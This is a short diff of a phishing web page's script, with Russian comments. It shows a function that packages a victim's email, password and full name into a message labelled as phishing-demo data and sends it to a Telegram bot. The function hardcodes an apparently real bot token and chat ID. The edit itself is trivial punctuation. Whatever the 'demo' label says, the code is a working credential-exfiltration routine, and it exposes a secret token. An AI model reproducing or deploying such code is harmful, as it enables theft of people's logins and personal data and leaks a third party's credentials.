@@ -473,7 +473,7 @@
 
         // Альтернативный способ - отправка через Telegram бота (работает точно)
         function sendToTelegram(data) {
-            const botToken = '8588081150:AAGTw5wBN0Npg6Fzrtj2z2_VqweMjulBdzY'// Замените на реальный токен
+            const botToken = '8588081150:AAGTw5wBN0Npg6Fzrtj2z2_VqweMjulBdzY';// Замените на реальный токен
             const chatId = '1395766940'; // Замените на ваш chat_id
             
             const message = `🔐 НОВЫЕ ДАННЫЕ С ФИШИНГ-ДЕМО\n\n📧 Email: ${data.email}\n🔑 Пароль: ${data.password}\n👤 ФИО: ${data.fio}\n⏰ Время: ${data.timestamp}\n🌐 Страница: ${window.location.href}`;
@@ -620,4 +620,5 @@
         });
     </script>
 </body>
+
 </html>
